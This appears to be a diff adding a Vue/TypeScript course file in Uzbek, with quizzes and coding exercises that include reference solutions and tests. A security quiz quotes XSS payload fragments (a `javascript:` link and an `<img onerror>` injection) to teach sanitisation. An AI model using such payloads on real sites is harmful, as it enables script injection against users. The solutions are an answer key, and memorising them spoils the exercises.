+Jamoa rahbari: “TypeScript 7 chiqdi, 10 baravar tez. Nuxt loyihamizni bugun o‘tkazamiz.”
+--- pick
+Asosiy to‘siq nima?
++ Vue vositalari (`vue-tsc`, Volar) kompilyatorning dasturiy API’siga tayanadi, 7.0 da esa u barqaror emas :: `.vue` fayllarni tekshirish shu API orqali ishlaydi. U tayyor bo‘lmaguncha vositalar 6.0 da qoladi.
+- TypeScript 7 da tiplar boshqacha yoziladi :: Til deyarli o‘sha: asosiy farq — kompilyator Go’da qayta yozilgan.
+- Nuxt TypeScript’ni umuman ishlatmaydi :: Ishlatadi: `nuxt typecheck` va editor yordamchisi shunga tayanadi.
+--- order
+Xavfsiz yo‘lni tartiblang.
+1. Loyiha va editor 6.0 da qoladi, qaror ADR’da yoziladi
+2. CI’da 7.0 ni alohida skriptda, faqat `.ts` fayllar uchun sinab ko‘rish :: Tezlik foydasini xavfsiz o‘lchaysiz.
+3. Vue vositalari 7.x ni qo‘llashini rasmiy e’londan tekshirish
+4. Butun loyihani o‘tkazish
+
+=== 3.13
+mode: code
+lang: ts
+libs: vue
+--- note
+<code>submit</code> ni yozing: xato bo‘lsa, har maydonning birinchi xabari <code>errors</code> ga tushsin va so‘rov ketmasin; xato bo‘lmasa, <code>errors</code> tozalansin va tekshirilgan qiymat <code>POST /api/tasks</code> ga yuborilsin.
+--- dts
+declare function $fetch(url: string, opts?: { method?: string; body?: unknown }): Promise<unknown>
+--- prelude
+const sent = []
+async function $fetch(url, opts) { sent.push({ url, ...opts }); return {} }
+--- starter
+import { ref } from 'vue'
+import { z } from 'zod'
+
+const CreateTaskSchema = z.object({
+  title: z.string().trim().min(3, 'Kamida 3 ta belgi yozing'),
+  dueDate: z.iso.date('Sana YYYY-MM-DD ko‘rinishida bo‘lsin').optional(),
+})
+type CreateTaskInput = z.infer<typeof CreateTaskSchema>
+
+const form = ref<{ title: string; dueDate?: string }>({ title: '' })
+const errors = ref<Partial<Record<keyof CreateTaskInput, string>>>({})
+
+async function submit() {
+  // TODO
+}
+
+form.value = { title: ' a ', dueDate: '31.12.2026' }
+await submit()
+console.log(errors.value)
+--- solution
+import { ref } from 'vue'
+import { z } from 'zod'
+
+const CreateTaskSchema = z.object({
+  title: z.string().trim().min(3, 'Kamida 3 ta belgi yozing'),
+  dueDate: z.iso.date('Sana YYYY-MM-DD ko‘rinishida bo‘lsin').optional(),
+})
+type CreateTaskInput = z.infer<typeof CreateTaskSchema>
+
+const form = ref<{ title: string; dueDate?: string }>({ title: '' })
+const errors = ref<Partial<Record<keyof CreateTaskInput, string>>>({})
+
+async function submit() {
+  const r = CreateTaskSchema.safeParse(form.value)
+  if (!r.success) {
+    const fields = z.flattenError(r.error).fieldErrors
+    errors.value = { title: fields.title?.[0], dueDate: fields.dueDate?.[0] }
+    return
+  }
+  errors.value = {}
+  await $fetch('/api/tasks', { method: 'POST', body: r.data })
+}
+
+form.value = { title: ' a ', dueDate: '31.12.2026' }
+await submit()
+console.log(errors.value)
+--- types
+//# submit — asinxron funksiya
+type _ = Expect<Equal<ReturnType<typeof submit>, Promise<void>>>
+--- tests
+beforeEach(() => { sent.length = 0; errors.value = {} })
+test('ikki maydon xato: ikkala xabar ham chiqadi, so‘rov ketmaydi', async () => {
+  form.value = { title: ' a ', dueDate: '31.12.2026' }
+  await submit()
+  expect(errors.value.title).toBe('Kamida 3 ta belgi yozing')
+  expect(errors.value.dueDate).toBe('Sana YYYY-MM-DD ko‘rinishida bo‘lsin')
+  expect(sent.length).toBe(0)
+})
+test('xato tuzatilsa, eski xabarlar yo‘qoladi', async () => {
+  form.value = { title: '' }; await submit()
+  form.value = { title: 'Deploy' }; await submit()
+  expect(Object.values(errors.value).filter(Boolean)).toEqual([])
+})
+test('tekshirilgan (trim qilingan) qiymat POST bilan ketadi', async () => {
+  form.value = { title: '  Hisobot  ', dueDate: '2026-12-31' }
+  await submit()
+  expect(sent).toEqual([{ url: '/api/tasks', method: 'POST', body: { title: 'Hisobot', dueDate: '2026-12-31' } }])
+})
+
+=== @pinia
+--- body
+// Pinia’ning kichik modeli: qoidalari haqiqiysiniki bilan bir xil
+const __stores = new Map()
+function defineStore(id, def) {
+  return () => {
+    if (!__stores.has(id)) {
+      let s
+      if (typeof def === 'function') {
+        s = Vue.reactive({ $id: id, ...Vue.effectScope(true).run(def) })
+        if (!s.$reset) s.$reset = () => { throw new Error(`Store "${id}" is built using the setup syntax and does not implement $reset().`) }
+      } else {
+        const state = Vue.reactive(def.state())
+        s = Vue.reactive({ $id: id, ...Vue.toRefs(state), $reset() { Object.assign(state, def.state()) } })
+        for (const k in def.actions || {}) s[k] = def.actions[k].bind(s)
+      }
+      __stores.set(id, s)
+    }
+    return __stores.get(id)
+  }
+}
+function storeToRefs(s) {
+  const raw = Vue.toRaw(s), out = {}
+  for (const k in raw) if (Vue.isRef(raw[k]) || Vue.isReactive(raw[k])) out[k] = Vue.toRef(s, k)
+  return out
+}
+
+=== 1.8
+mode: code
+lang: js
+--- note
+<code>layouts</code> — brauzer sahifani necha marta majburan qayta hisoblagani. Ishga tushirib sonini ko‘ring, keyin <code>fit</code> ni shunday o‘zgartiringki, son 1 dan oshmasin.
+--- prelude
+let layouts = 0, dirty = true
+// Haqiqiy brauzerdagidek: o‘lcham o‘qilganda, undan oldin uslub o‘zgargan bo‘lsa, layout qayta hisoblanadi
+const container = { get clientWidth() { if (dirty) { layouts++; dirty = false } return 900 } }
+const items = Array.from({ length: 200 }, (_, i) => ({ id: 't' + i }))
+const els = {}
+const document = { getElementById: id => (els[id] ||= { style: { w: '', get width() { return this.w }, set width(v) { this.w = v; dirty = true } }, names: new Set(), classList: { add(c) { els[id].names.add(c); dirty = true } } }) }
+--- starter
+function fit(items) {
+  items.forEach(item => {
+    const el = document.getElementById(item.id)
+    el.style.width = container.clientWidth / 3 + 'px'
+    el.classList.add('ready')
+  })
+}
+
+fit(items)
+console.log('Majburiy layout:', layouts)
+--- solution
+function fit(items) {
+  const width = container.clientWidth / 3 + 'px'   // bir marta o‘qiymiz
+  items.forEach(item => {
+    const el = document.getElementById(item.id)
+    el.style.width = width
+    el.classList.add('ready')
+  })
+}
+
+fit(items)
+console.log('Majburiy layout:', layouts)
+--- tests
+const run = () => { layouts = 0; dirty = true; for (const k in els) { els[k].style.width = ''; els[k].names.clear() } dirty = true; fit(items); return layouts }
+test('200 ta element uchun ko‘pi bilan 1 ta majburiy layout', () => expect(run()).toBeLessThanOrEqual(1))
+test('har element kengligi uchdan bir', () => { run(); for (const i of items) if (!/^300px$|calc\(100% ?\/ ?3\)|33\.3/.test(els[i.id].style.width)) throw new Error(`${i.id}: ${els[i.id].style.width || 'kenglik yo‘q'}`) })
+test('har element “ready” sinfini oladi', () => { run(); expect(items.every(i => els[i.id].names.has('ready'))).toBe(true) })
+
+=== 2.12
+mode: quiz
+--- intro
+Kanban doskasida 2000 ta vazifa bor. Sudrab ko‘chirish paytida vazifa id bo‘yicha tez-tez topiladi va yangilanadi.
+--- pick
+Vazifalarni qaysi tuzilmada saqlaysiz?
++ `Map<id, Task>` :: `get` va `set` — O(1), qo‘shilish tartibi saqlanadi, tez-tez o‘chirish va qo‘shishga mo‘ljallangan.
+- `Task[]` va `tasks.find(...)` :: Har harakatda 2000 tagacha elementni aylanadi. Sudrash paytida bu sekundiga o‘nlab marta takrorlanadi.
+- `Set<Task>` :: `Set` obyektni havola bo‘yicha saqlaydi, id bo‘yicha topib bermaydi.
+--- pick
+Id kalit bo‘lsa, oddiy obyekt `{}` dan ko‘ra `Map` nimasi bilan yaxshi?
++ `size` bor, istalgan kalit turi mumkin, meros kalitlar (`toString`) bilan to‘qnashmaydi :: Ko‘p qo‘shib-o‘chirishda ham tezroq.
+- `Map` avtomatik JSON’ga aylanadi :: Aksincha: `JSON.stringify(new Map())` — `{}`. Yuborishdan oldin massivga aylantirish kerak.
+- `Map` doim kam xotira oladi :: Bu shart emas. Farqi — xatti-harakatida, xotirada emas.
+--- pick
+Ustunlardagi tartibni qayerda saqlaysiz?
++ Alohida: `Record<Status, string[]>` — har ustun uchun faqat id’lar ro‘yxati :: Ko‘chirish — ikki kichik massivni o‘zgartirish. Vazifaning o‘zi bitta joyda qoladi.
+- Har ustunda vazifalarning to‘liq nusxasi :: Bitta vazifa ikki joyda bo‘lsa, ulardan biri albatta eskiradi.
+- `Map` ichidagi tartibga tayanib :: `Map` tartibi — qo‘shilish tartibi. Uni o‘rtadan o‘zgartirib bo‘lmaydi.
+
+=== 4.1
+mode: quiz
+opts: `v-if` | `v-show` | `v-if` + `defineAsyncComponent`
+--- intro
+Har holatda qaysi biri mos?
+--- pick
+Admin bo‘lmagan odamga “O‘chirish” tugmasi ko‘rsatilmasin.
+= `v-if` :: Ruxsat kamdan-kam o‘zgaradi, tugma DOM’da umuman bo‘lmaydi. Haqiqiy himoya baribir serverda.
+~ `v-show` :: Tugma DOM’da qoladi, faqat `display: none`. Uni DevTools’da ko‘rsatish qiyin emas.
+~ `v-if` + `defineAsyncComponent` :: Bitta tugma uchun alohida fayl yuklash ortiqcha.
+--- pick
+Kanban kartasiga sichqoncha kelganda chiqadigan amallar paneli.
+= `v-show` :: Tez-tez almashadi: element bir marta yaratiladi, keyin faqat ko‘rinishi o‘zgaradi.
+~ `v-if` :: Har safar element yaratib, yo‘q qilinadi. Yuzta kartada bu seziladi.
+~ `v-if` + `defineAsyncComponent` :: Birinchi marta ochilganda fayl yuklanishini kutadi. Kichik panel uchun ortiqcha.
+--- pick
+Og‘ir grafikli, kamdan-kam ochiladigan “Statistika” bo‘limi.
+= `v-if` + `defineAsyncComponent` :: Ochilmaguncha grafik kutubxonasi ham yuklanmaydi.
+~ `v-if` :: Komponent yaratilmaydi, lekin uning kodi asosiy bundle ichida baribir yuklanadi.
+~ `v-show` :: Og‘ir komponent hech kim ko‘rmasa ham darhol yaratiladi.
+
+=== 4.3
+mode: quiz
+opts: `computed` | `watch`
+--- intro
+Qoida: qiymat kerak bo‘lsa — `computed`, harakat (yon ta’sir) kerak bo‘lsa — `watch`.
+--- pick
+Tanlangan vazifalar soni.
+= `computed` :: Boshqa holatdan hisoblanadigan qiymat.
+~ `watch` :: Unda qo‘shimcha `ref` va uni yangilab turish kerak bo‘ladi, birinchi qiymat esa bo‘sh qoladi.
+--- pick
+Qidiruv so‘zi o‘zgarganda API’ga so‘rov yuborish.
+= `watch` :: Asinxron yon ta’sir. Debounce ham kerak.
+~ `computed` :: `computed` ichida so‘rov yuborilmaydi: u toza bo‘lishi va darhol qiymat qaytarishi kerak.
+--- pick
+Forma qoralamasini har o‘zgarishda `localStorage` ga yozish.
+= `watch` :: `{ deep: true }` bilan. Tayyor yechim — VueUse `useStorage`.
+~ `computed` :: Bu yerda qiymat emas, yozish amali kerak.
+--- pick
+Muddati o‘tgan vazifalar ro‘yxati.
+= `computed` :: Filtrlangan ro‘yxat — hosila. Vazifalar o‘zgarsa, o‘zi yangilanadi.
+~ `watch` :: Ro‘yxatni ikkinchi `ref` da saqlasangiz, u bir kuni eskirib qoladi.
+
+=== 4.4
+mode: code
+lang: vue
+preview: yes
+--- note
+<code>TaskRow</code> ota komponentning ma’lumotini o‘zgartiryapti, shuning uchun <code>App</code> o‘zgarishdan bexabar. Bola faqat <code>statusChange</code> hodisasini (id va yangi status bilan) yuborsin, o‘zgartirish va jurnalga yozish <code>App</code> da bo‘lsin.
+--- starter
+<!-- fayl: TaskRow.vue -->
+<script setup>
+const props = defineProps({ task: Object })
+function finish() {
+  props.task.status = 'done'
+}
+</script>
+
+<template>
+  <li>{{ task.title }} — <b>{{ task.status }}</b> <button type="button" @click="finish">Bajarildi</button></li>
+</template>
+
+<!-- fayl: App.vue -->
+<script setup>
+import { ref } from 'vue'
+const tasks = ref([
+  { id: 't1', title: 'Deploy', status: 'todo' },
+  { id: 't2', title: 'Hisobot', status: 'todo' },
+])
+const log = ref([])
+function change(id, status) {
+  // TODO: vazifani yangilang va jurnalga yozing
+}
+</script>
+
+<template>
+  <ul><TaskRow v-for="t in tasks" :key="t.id" :task="t" /></ul>
+  <p class="log">Jurnal: {{ log.length }} ta o‘zgarish</p>
+</template>
+--- tests
+const row = () => mount(TaskRow, { props: { task: Object.freeze({ id: 't1', title: 'Deploy', status: 'todo' }) }, on: ['statusChange'] })
+test('bola props’ni o‘zgartirmaydi, hodisa yuboradi', async () => {
+  const w = row()
+  await w.find('button').trigger('click')
+  expect((w.emitted().statusChange || [])[0]).toEqual(['t1', 'done'])
+})
+test('App vazifani yangilaydi', async () => {
+  const w = mount(App)
+  await w.find('button').trigger('click')
+  expect(w.find('b').text()).toBe('done')
+  expect(w.findAll('b')[1].text()).toBe('todo')
+})
+test('App har o‘zgarishni jurnalga yozadi', async () => {
+  const w = mount(App)
+  await w.find('button').trigger('click')
+  expect(w.find('.log').text()).toContain('1 ta')
+})
+--- solution
+<!-- fayl: TaskRow.vue -->
+<script setup>
+const props = defineProps({ task: Object })
+const emit = defineEmits(['statusChange'])
+function finish() {
+  emit('statusChange', props.task.id, 'done')
+}
+</script>
+
+<template>
+  <li>{{ task.title }} — <b>{{ task.status }}</b> <button type="button" @click="finish">Bajarildi</button></li>
+</template>
+
+<!-- fayl: App.vue -->
+<script setup>
+import { ref } from 'vue'
+const tasks = ref([
+  { id: 't1', title: 'Deploy', status: 'todo' },
+  { id: 't2', title: 'Hisobot', status: 'todo' },
+])
+const log = ref([])
+function change(id, status) {
+  const task = tasks.value.find(t => t.id === id)
+  task.status = status
+  log.value.push({ id, status, at: Date.now() })
+}
+</script>
+
+<template>
+  <ul><TaskRow v-for="t in tasks" :key="t.id" :task="t" @status-change="change" /></ul>
+  <p class="log">Jurnal: {{ log.length }} ta o‘zgarish</p>
+</template>
+
+=== 4.9
+mode: code
+lang: vue
+preview: yes
+--- note
+Tinglovchi va taymer <code>setup</code> da qo‘yilgan: SSR’da <code>window</code> yo‘q, komponent yopilgach esa ular ishlayveradi. Ikkalasini to‘g‘ri hook’larga ko‘chiring va tozalang.
+--- starter
+<!-- fayl: App.vue -->
+<script setup>
+import { ref } from 'vue'
+
+const width = ref(0)
+const checks = ref(0)
+const onResize = () => { width.value = window.innerWidth }
+const poll = () => { checks.value++ }
+
+window.addEventListener('resize', onResize)
+setInterval(poll, 30_000)
+</script>
+
+<template>
+  <p class="lc">Kenglik: {{ width }} px · tekshiruvlar: {{ checks }}</p>
+</template>
+--- tests
+const add = window.addEventListener, rem = window.removeEventListener
+let on, early
+beforeEach(() => {
+  on = new Set(); early = false
+  window.addEventListener = (t, f, o) => { if (t === 'resize') { on.add(f); if (!document.querySelector('#__tests .lc')) early = true } return add.call(window, t, f, o) }
+  window.removeEventListener = (t, f, o) => { if (t === 'resize') on.delete(f); return rem.call(window, t, f, o) }
+  vi.useFakeTimers()
+})
+afterEach(() => { window.addEventListener = add; window.removeEventListener = rem; vi.useRealTimers() })
+test('tinglovchi mount bo‘lgandan keyin qo‘shiladi', () => {
+  const w = mount(App)
+  expect(on.size).toBe(1)
+  if (early) throw new Error('addEventListener setup paytida chaqirildi: serverda window yo‘q')
+  w.unmount()
+})
+test('har 30 soniyada tekshiradi', async () => {
+  const w = mount(App)
+  vi.advanceTimersByTime(90_000); await nextTick()
+  expect(w.text()).toContain('tekshiruvlar: 3')
+  w.unmount()
+})
+test('komponent yopilsa, tinglovchi olib tashlanadi', () => {
+  const w = mount(App); w.unmount()
+  expect(on.size).toBe(0)
+})
+test('komponent yopilsa, taymer to‘xtaydi', () => {
+  const w = mount(App); w.unmount()
+  const before = vi.getTimerCount()
+  expect(before).toBe(0)
+})
+--- solution
+<!-- fayl: App.vue -->
+<script setup>
+import { ref, onMounted, onUnmounted } from 'vue'
+
+const width = ref(0)
+const checks = ref(0)
+const onResize = () => { width.value = window.innerWidth }
+const poll = () => { checks.value++ }
+let timer
+
+onMounted(() => {
+  onResize()
+  window.addEventListener('resize', onResize)
+  timer = setInterval(poll, 30_000)
+})
+onUnmounted(() => {
+  window.removeEventListener('resize', onResize)
+  clearInterval(timer)
+})
+</script>
+
+<template>
+  <p class="lc">Kenglik: {{ width }} px · tekshiruvlar: {{ checks }}</p>
+</template>
+
+=== 4.10
+mode: quiz
+--- intro
+Vazifa izohlari komponenti. `comment` ni istalgan foydalanuvchi yozadi.
+--- line
+Qaysi qatorlar xavfli?
+```vue
+<a :href="comment.author.website">{{ comment.author.name }}</a>
+<div v-html="marked(comment.body)" />
+<p :title="comment.body">{{ comment.body }}</p>
+```
++ 1 :: `website` qiymati `javascript:…` bo‘lsa, havola bosilganda kod ishlaydi.
++ 2 :: Markdown ichida HTML ham o‘tadi: `<img src=x onerror=…>` darhol ishlaydi.
+- 3 :: Atribut va `{{ }}` qiymatini Vue o‘zi escape qiladi: matn matnligicha qoladi.
+--- pick
+1-qatorni nima himoya qiladi?
++ Faqat `http:` va `https:` bilan boshlangan manzilni o‘tkazadigan `safeUrl()` :: Sxemani tekshirish kerak, qolgani — oddiy matn.
+- `encodeURI(website)` :: `javascript:alert(1)` ichida kodlanadigan belgi yo‘q, u o‘zgarmay o‘tadi.
+- `target="_blank"` qo‘shish :: Bu faqat qayerda ochilishini o‘zgartiradi.
+--- pick
+2-qatorni qanday tuzatasiz?
++ `v-html="DOMPurify.sanitize(marked(comment.body))"` :: Avval Markdown → HTML, keyin tozalash. Teskarisi noto‘g‘ri: tozalangandan keyin yana HTML paydo bo‘ladi.
+- `v-html="marked(DOMPurify.sanitize(comment.body))"` :: Tartib teskari: tozalagich Markdown’ni ko‘rmaydi, HTML esa undan keyin yaratiladi.
+- `body` dan `<script>` so‘zini olib tashlash :: `onerror`, `onload`, `<svg>`, `<iframe>` va boshqa yo‘llar qoladi.
+
+=== 4.11
+mode: code
+lang: ts
+libs: vue
+--- note
+Uchta qismni to‘ldiring: tipli kalit, <code>provideForm</code> (AppForm setup’ida chaqiriladi) va <code>useFormField</code> (FormField setup’ida). Maydon formadan tashqarida ishlatilsa, <code>AppForm</code> so‘zi bor aniq xato bersin.
+--- starter
+import { computed, inject, provide, type InjectionKey, type Ref } from 'vue'
+
+export interface FormCtx {
+  errors: Ref<Record<string, string>>
+  register: (name: string) => void
+}
+
+const FormKey = 'form'
+
+function provideForm(ctx: FormCtx) {
+  // TODO
+}
+
+function useFormField(name: string) {
+  const form = inject(FormKey)
+  // TODO: ro‘yxatdan o‘tish va shu maydon xatosi
+  return { error: computed(() => '') }
+}
+--- solution
+import { computed, inject, provide, type InjectionKey, type Ref } from 'vue'
+
+export interface FormCtx {
+  errors: Ref<Record<string, string>>
+  register: (name: string) => void
+}
+
+const FormKey: InjectionKey<FormCtx> = Symbol('form')
+
+function provideForm(ctx: FormCtx) {
+  provide(FormKey, ctx)
+}
+
+function useFormField(name: string) {
+  const form = inject(FormKey)
+  if (!form) throw new Error('FormField faqat AppForm ichida ishlatiladi')
+  form.register(name)
+  return { error: computed(() => form.errors.value[name]) }
+}
+--- types
+//# FormKey — InjectionKey<FormCtx> :: Satr kalit tip bermaydi: `inject` natijasi `unknown` bo‘lib qoladi.
+type _ = Expect<Equal<typeof FormKey, InjectionKey<FormCtx>>>
+//# inject(FormKey) o‘zi tipni biladi
+const f = inject(FormKey)
+type _ = Expect<Equal<typeof f, FormCtx | undefined>>
+//# error — satrli computed
+const { error } = useFormField('title')
+const s: string | undefined = error.value
+--- tests
+const Field = { props: ['name'], setup(p) { const f = useFormField(p.name); return () => Vue.h('i', f.error.value || 'xato yo‘q') } }
+const Deep = { render: () => Vue.h('section', Vue.h('div', Vue.h(Field, { name: 'title' }))) }
+const make = () => { const names = [], errors = Vue.ref({}); return { names, errors, C: { setup() { provideForm({ errors, register: n => names.push(n) }); return () => Vue.h(Deep) } } } }
+test('istalgan chuqurlikdagi maydon ro‘yxatdan o‘tadi', () => { const t = make(); mount(t.C); expect(t.names).toEqual(['title']) })
+test('forma xatosi maydonda ko‘rinadi va yangilanadi', async () => {
+  const t = make(), w = mount(t.C)
+  expect(w.text()).toBe('xato yo‘q')
+  t.errors.value = { title: 'Majburiy' }; await nextTick()
+  expect(w.text()).toBe('Majburiy')
+})
+test('formadan tashqarida — aniq xato', () => { let m = ''; const app = Vue.createApp(Deep); app.config.errorHandler = e => { m ||= e.message }; try { app.mount(document.createElement('div')) } catch (e) { m ||= e.message } expect(m).toContain('AppForm') })
+
+=== 4.12
+mode: quiz
+--- intro
+3000 vazifali doskada har sudrashdan keyin UI 400 ms qotadi. `tasks` — `ref<Task[]>`, har karta — `TaskCard`, saralash template’da: `sortTasks(tasks)`.
+--- many
+Qaysi o‘zgarishlar haqiqatan yordam beradi?
++ `shallowRef` va o‘zgarmas yangilash: `tasks.value = tasks.value.map(…)` :: 3000 obyektni chuqur kuzatish yo‘qoladi.
++ Saralashni `computed` ga chiqarish :: Har renderda emas, faqat ma’lumot o‘zgarganda saralanadi.
++ Virtual scroll yoki ustun bo‘yicha sahifalash :: Ekranda ko‘rinmaydigan 2900 ta karta umuman chizilmaydi.
++ Kartaga `v-memo="[t.id, t.version]"` :: O‘zgarmagan kartalar qayta solishtirilmaydi.
+- `v-for` da `:key="index"` ishlatish :: Teskarisi: karta ko‘chganda indekslar suriladi va Vue hamma kartani qayta yozadi.
+- `watch(tasks, save, { deep: true })` qo‘shish :: Chuqur kuzatuv ishni ko‘paytiradi.
+--- pick
+Birinchi qadam nima?
++ Vue DevTools yoki Performance panelida o‘lchash :: Qaysi qism 400 ms olayotganini bilmasdan tuzatish — taxmin. Tuzatgandan keyin yana o‘lchanadi.
+- Hamma o‘zgarishni birdan qilish :: Qaysi biri yordam berganini bilmay qolasiz.
+- Boshqa framework’ga o‘tish :: Muammo ma’lumot hajmi va ortiqcha ishda, framework’da emas.
+
+=== 4.14
+mode: code
+lang: vue
+preview: yes
+--- note
+Ro‘yxat boshida bo‘sh, foiz esa belgilaganda o‘zgarmaydi. Hosila qiymatlarni <code>computed</code> ga o‘tkazing. <code>watch</code> faqat yon ta’sir uchun qolsin: har o‘zgarishda ro‘yxat <code>save(items)</code> bilan saqlansin.
+--- prelude
+const saved = []
+const save = v => saved.push(JSON.parse(JSON.stringify(v)))
+--- starter
+<!-- fayl: App.vue -->
+<script setup>
+import { ref, watch } from 'vue'
+
+const items = ref([
+  { id: 1, title: 'API', done: true },
+  { id: 2, title: 'Dizayn', done: false },
+])
+const q = ref('')
+
+const shown = ref([])
+watch(q, () => { shown.value = items.value.filter(t => t.title.toLowerCase().includes(q.value.toLowerCase())) })
+
+const percent = ref(0)
+watch(items, () => { percent.value = Math.round((items.value.filter(t => t.done).length / items.value.length) * 100) })
+</script>
+
+<template>
+  <input v-model="q" type="search" placeholder="Qidirish" />
+  <p class="pct">Bajarildi: {{ percent }}%</p>
+  <ul>
+    <li v-for="t in shown" :key="t.id"><label><input v-model="t.done" type="checkbox" /> {{ t.title }}</label></li>
+  </ul>
+</template>
+--- tests
+beforeEach(() => { saved.length = 0 })
+test('ro‘yxat va foiz darhol to‘g‘ri', () => {
+  const w = mount(App)
+  expect(w.findAll('li').length).toBe(2)
+  expect(w.find('.pct').text()).toContain('50%')
+})
+test('belgilansa, foiz yangilanadi', async () => {
+  const w = mount(App)
+  const box = w.findAll('input[type=checkbox]')[1]
+  box.element.checked = true; await box.trigger('change'); await nextTick()
+  expect(w.find('.pct').text()).toContain('100%')
+})
+test('qidiruv ishlaydi', async () => {
+  const w = mount(App)
+  await w.find('input[type=search]').setValue('diz'); await nextTick()
+  expect(w.findAll('li').length).toBe(1)
+})
+test('har o‘zgarish saqlanadi (chuqur kuzatuv)', async () => {
+  const w = mount(App)
+  const box = w.findAll('input[type=checkbox]')[1]
+  box.element.checked = true; await box.trigger('change'); await nextTick()
+  expect(saved.length).toBeGreaterThan(0)
+  expect(saved.at(-1)[1].done).toBe(true)
+})
+--- solution
+<!-- fayl: App.vue -->
+<script setup>
+import { ref, computed, watch } from 'vue'
+
+const items = ref([
+  { id: 1, title: 'API', done: true },
+  { id: 2, title: 'Dizayn', done: false },
+])
+const q = ref('')
+
+const shown = computed(() => items.value.filter(t => t.title.toLowerCase().includes(q.value.toLowerCase())))
+const percent = computed(() => Math.round((items.value.filter(t => t.done).length / items.value.length) * 100))
+
+watch(items, v => save(v), { deep: true })
+</script>
+
+<template>
+  <input v-model="q" type="search" placeholder="Qidirish" />
+  <p class="pct">Bajarildi: {{ percent }}%</p>
+  <ul>
+    <li v-for="t in shown" :key="t.id"><label><input v-model="t.done" type="checkbox" /> {{ t.title }}</label></li>
+  </ul>
+</template>
+
+=== 5.3
+mode: code
+lang: js
+libs: vue
+--- note
+Tugma “Yuklanmoqda…” holatiga hech qachon o‘tmayapti. Store’dan olishni tuzating: <code>pending</code> reaktiv qolsin, <code>load</code> esa oddiy funksiya.
+--- prelude
+@include pinia
+const useBoardStore = defineStore('board', () => {
+  const pending = Vue.ref(false), tasks = Vue.ref([])
+  async function load() { pending.value = true; await sleep(20); tasks.value = ['Deploy', 'Hisobot']; pending.value = false }
+  return { pending, tasks, load }
+})
+--- starter
+import { computed } from 'vue'
+
+function setup() {
+  const { pending, tasks, load } = useBoardStore()
+  const label = computed(() => (pending?.value ?? pending) ? 'Yuklanmoqda…' : `${(tasks.value ?? tasks).length} ta vazifa`)
+  return { label, load }
+}
+
+const { label, load } = setup()
+const p = load()
+console.log(label.value)   // “Yuklanmoqda…” bo‘lishi kerak edi
+await p
+console.log(label.value)
+--- solution
+import { computed } from 'vue'
+
+function setup() {
+  const board = useBoardStore()
+  const { pending, tasks } = storeToRefs(board)
+  const { load } = board
+  const label = computed(() => pending.value ? 'Yuklanmoqda…' : `${tasks.value.length} ta vazifa`)
+  return { label, load }
+}
+
+const { label, load } = setup()
+const p = load()
+console.log(label.value)
+await p
+console.log(label.value)
+--- tests
+beforeEach(() => __stores.clear())
+test('yuklash paytida yozuv almashadi', async () => { const { label, load } = setup(); const p = load(); expect(label.value).toBe('Yuklanmoqda…'); await p })
+test('tugagach, vazifalar soni chiqadi', async () => { const { label, load } = setup(); await load(); expect(label.value).toBe('2 ta vazifa') })
+
+=== 5.4
+mode: quiz
+opts: Pinia | `useFetch` / Pinia Colada | URL (`route.query`) | Pinia + `useStorage` | Forma composable’i | Komponentdagi `ref`
+--- intro
+Har holat qayerda saqlanishi kerak?
+--- pick
+Joriy foydalanuvchi profili.
+= Pinia :: Butun ilovaga kerak, bir marta olinadi.
+~ Komponentdagi `ref` :: Header ham, sozlamalar ham, ruxsatlar ham undan foydalanadi.
+~ URL (`route.query`) :: Profil manzilda ko‘rinmasligi kerak.
+--- pick
+Loyihadagi vazifalar ro‘yxati.
+= `useFetch` / Pinia Colada :: Bu server holati: kesh, qayta yuklash, eskirish — shu vositalarning ishi.
+~ Pinia :: Bo‘ladi, lekin kesh va invalidatsiyani qo‘lda yozasiz.
+~ Komponentdagi `ref` :: Boshqa sahifadan qaytganda hammasi qayta yuklanadi.
+--- pick
+“Faqat menga biriktirilganlar” filtri.
+= URL (`route.query`) :: Havolani ulashsa bo‘ladi, sahifa yangilansa ham saqlanadi, “orqaga” tugmasi ishlaydi.
+~ Pinia :: Ishlaydi, lekin havolani yuborgan odamingiz boshqa ro‘yxatni ko‘radi.
+~ Komponentdagi `ref` :: Sahifa yangilanganda filtr yo‘qoladi.
+--- pick
+Yon panel yig‘ilganmi.
+= Pinia + `useStorage` :: Foydalanuvchi sozlamasi: ertaga ham o‘sha holatda ochilsin.
+~ URL (`route.query`) :: Havola yuborsangiz, boshqa odamning paneli ham yig‘iladi.
+~ Pinia :: Sahifa yangilanganda unutiladi.
+--- pick
+Yangi vazifa formasining qoralamasi.
+= Forma composable’i :: Faqat shu formaga kerak. Yo‘qolmasin desangiz, `sessionStorage` ga ham yoziladi.
+~ Pinia :: Global holat uchun juda mahalliy narsa.
+~ URL (`route.query`) :: Har harfda manzil o‘zgaradi.
+--- pick
+Dropdown ochiqmi.
+= Komponentdagi `ref` :: Shu komponentdan tashqarida hech kimga kerak emas.
+~ Pinia :: Ikki dropdown bo‘lsa, ikkalasi birga ochiladi.
+
+=== 5.7
+mode: quiz
+opts: `useDocumentVisibility` | `useClipboard` | `onClickOutside` | `useTimeAgo` | `useVirtualList`
+--- intro
+Qaysi VueUse funksiyasi mos?
+--- pick
+Foydalanuvchi boshqa tabga o‘tsa, server so‘rovlari to‘xtasin.
+= `useDocumentVisibility` :: `useIntervalFn` ning `pause` va `resume` funksiyalari bilan birga.
+~ `onClickOutside` :: U sahifa ichidagi bosishlarni kuzatadi, tabni emas.
+--- pick
+“Nusxalandi!” belgisi 1,5 soniya ko‘rinib tursin.
+= `useClipboard` :: `copied` o‘zi `true` bo‘lib, keyin o‘zi `false` ga qaytadi.
+~ `useTimeAgo` :: U vaqtni matnga aylantiradi.
+--- pick
+Modal tashqarisiga bosilganda yopilsin.
+= `onClickOutside` :: Element ref’i va callback beriladi, tozalashni o‘zi qiladi.
+--- pick
+Izoh yonida “3 daqiqa oldin”.
+= `useTimeAgo` :: Vaqt o‘tishi bilan matn o‘zi yangilanadi.
+--- pick
+10 000 qatorli log.
+= `useVirtualList` :: Faqat ko‘rinib turgan qatorlar chiziladi.
+
+=== 5.8
+mode: code
+lang: js
+libs: vue
+--- note
+Logout’da hamma store tozalanishi kerak, lekin setup store’da <code>$reset</code> yo‘q. Uni o‘zingiz yozing: hamma holat, jumladan <code>filters</code>, boshlang‘ich ko‘rinishga qaytsin.
+--- prelude
+@include pinia
+const useThemeStore = defineStore('theme', { state: () => ({ dark: false }) })
+--- starter
+import { ref, reactive } from 'vue'
+
+const useBoardStore = defineStore('board', () => {
+  const tasks = ref([])
+  const filters = reactive({ status: 'all', q: '' })
+
+  return { tasks, filters }
+})
+
+function logout() {
+  useThemeStore().$reset()
